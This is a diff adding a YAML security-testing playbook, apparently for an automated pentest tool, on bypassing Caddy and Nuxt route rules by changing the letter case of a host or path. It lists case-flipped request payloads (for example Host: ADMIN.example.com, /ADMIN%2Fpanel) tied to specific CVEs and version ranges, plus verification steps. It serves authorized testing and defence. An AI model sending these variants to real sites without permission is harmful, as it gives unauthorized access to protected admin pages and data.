@@ -1,0 +1,143 @@
+schema_version: "1.1.0"
+id: route-rule-case-mismatch
+title: "Route rules that are case-sensitive while the router is not: ADMIN.example.com, /ADMIN%2Fpanel, /Admin/dashboard"
+summary: >
+  The rule that protects a route (an auth or deny matcher at the proxy, a framework's route
+  rules) compares the Host or path case-sensitively, while the thing that finally serves the
+  request (the backend, the page router) ignores case. Flip the case of one letter and the rule
+  no longer matches, the request falls through to a route without the check, and the same
+  content is served. 2026 advisories: Caddy's host matcher with more than 100 hosts and its
+  path matcher on %xx patterns, and Nuxt's routeRules (twice, the second an incomplete fix).
+  Distinct from middleware-path-encoding-bypass (percent-encoding, slashes, path parameters)
+  and host-header-backend-steering (steering to another backend): here only the letter case
+  changes.
+category: web-appsec
+tags: [case-sensitivity, route-matching, access-control, reverse-proxy, caddy, nuxt, route-rules]
+
+target:
+  kind: web
+  base_url_var: TARGET_URL
+
+surface:
+  description: >
+    Applies when a proxy or framework refuses a host or path with a rule (a 401 challenge, a
+    403, a redirect to login) while the backend or page router would serve the same content
+    under another letter case. Caddy (Server Caddy) with long host lists or escaped-path
+    matchers, and Nuxt apps that gate pages with routeRules appMiddleware.
+  required_signals:
+    - web.response.fingerprint.caddy
+    - web.response.fingerprint.nuxt
+    - access_control.function_level.enforced_at_edge
+    - access_control.function_level.enforced_by_path_prefix
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+  - name: protected_target
+    type: string
+    description: A host or path refused by a rule, e.g. Host admin.example.com, /admin%2Fpanel, /admin/dashboard.
+  - name: bypass_request
+    type: string
+    description: The case variant that was served.
+
+workflow_start: find-case-insensitive-target
+steps:
+  - id: find-case-insensitive-target
+    intent: >
+      Check that the thing serving the content ignores case: a public page under another case
+      (/About vs /about, WWW.example.com vs www.example.com) returns the same page, not a 404
+      or a redirect. If the backend is case-sensitive, a case flip only produces 404s and this
+      playbook does not apply.
+    impact: read_only
+    consumes: [TARGET_URL]
+    payloads:
+      - "GET {{TARGET_URL}}/About   vs   /about   (same page = case-insensitive routing)"
+      - "GET {{TARGET_URL}}/   Host: WWW.example.com   vs   www.example.com"
+    pivots:
+      on_completion: [baseline-control]
+
+  - id: baseline-control
+    intent: >
+      Find a host or path the rule refuses and record the refusal in its canonical case.
+    impact: read_only
+    consumes: [TARGET_URL]
+    payloads:
+      - "GET {{TARGET_URL}}/   Host: admin.example.com   expect: 401/403"
+      - "GET {{TARGET_URL}}/admin/dashboard   expect: 401/403 or a redirect to login"
+    success_indicators:
+      - kind: http
+        status: 401
+        match: "the protected host or path is refused in its canonical case"
+        confidence: high
+    captures:
+      - name: protected_target
+        from: derived
+    pivots:
+      on_success: [case-variants]
+      on_failure: [done-negative]
+
+  - id: case-variants
+    intent: >
+      Request the protected target with one or more letters in another case, one variant at a
+      time, without following redirects.
+    impact: noisy
+    consumes: [protected_target]
+    payloads:
+      - "Caddy host matcher with more than 100 hosts: Host: ADMIN.example.com, Admin.Example.Com   (caddy < 2.11.1, CVE-2026-27588; a shorter host list matches case-insensitively, so this only works on long lists, typically multi-tenant configs)"
+      - "Caddy path matcher on a pattern containing %xx: /ADMIN%2Fpanel for a rule on /admin%2Fpanel   (caddy < 2.11.1, CVE-2026-27587; plain patterns without % are lowercased and not affected)"
+      - "Nuxt routeRules appMiddleware auth gate: /Admin/dashboard or /ADMIN/dashboard for a rule on /admin/dashboard   (nuxt 3.11.0 to < 3.21.7, 4.0.0 to < 4.4.7, CVE-2026-53721; SSR returns the page with its useFetch/useAsyncData data)"
+      - "Nuxt after the first fix, for rule keys with an uppercase letter (/Admin, /Dashboard/**, rules derived from pages/Admin.vue): any case of the path, including the canonical one   (nuxt 3.21.7 to < 3.21.10, 4.4.7 to < 4.5.1, CVE-2026-71315)"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "the protected content served for a case variant of the refused host or path"
+        confidence: high
+        note: >
+          Confirmed in labs/reference on caddy 2.10.2: Host ADMIN.ridge.example skips a
+          101-host basic_auth route and /ADMIN%2Fpanel skips a 403 rule, both served by the
+          catch-all; caddy 2.11.1 refuses both.
+    captures:
+      - name: bypass_request
+        from: derived
+    pivots:
+      on_success: [verify]
+      on_failure: [done-negative]
+
+  - id: verify
+    intent: >
+      Confirm: the canonical case is still refused, the variant is served with the protected
+      content, from the same client and without credentials. Repeat once.
+    impact: read_only
+    consumes: [bypass_request]
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "protected content only under the case variant"
+        confidence: high
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+
+  - id: done-positive
+    intent: Terminal - a case variant of a protected host or path skipped the rule that protects it.
+    impact: read_only
+
+  - id: done-negative
+    intent: >
+      Terminal - the backend is case-sensitive, the rule folds case, or the content is also
+      protected by a check in the backend itself.
+    impact: read_only
+
+verified_against:
+  provenance: lab_verified
+  target_lab: labs/reference/route-rule-case-mismatch.lab.mjs
+  date: "2026-12-09"
+  source: "https://github.com/advisories/GHSA-x76f-jf84-rqj8"
+
+references:
+  - "https://github.com/advisories/GHSA-x76f-jf84-rqj8 (Caddy host matcher case-sensitive above 100 hosts, CVE-2026-27588, 2026-02-24)"
+  - "https://github.com/advisories/GHSA-g7pc-pc7g-h8jh (Caddy path matcher %xx branch skips lowercasing, CVE-2026-27587, 2026-02-24)"
+  - "https://github.com/advisories/GHSA-mm7m-92g8-7m47 (Nuxt routeRules case mismatch with vue-router, CVE-2026-53721, 2026-06-16)"
+  - "https://github.com/advisories/GHSA-hxvh-4h3w-prp9 (Nuxt route rules dropped for mixed-case keys, CVE-2026-71315, 2026-08-05)"
+  - "CWE-178 (Improper Handling of Case Sensitivity), CWE-863"
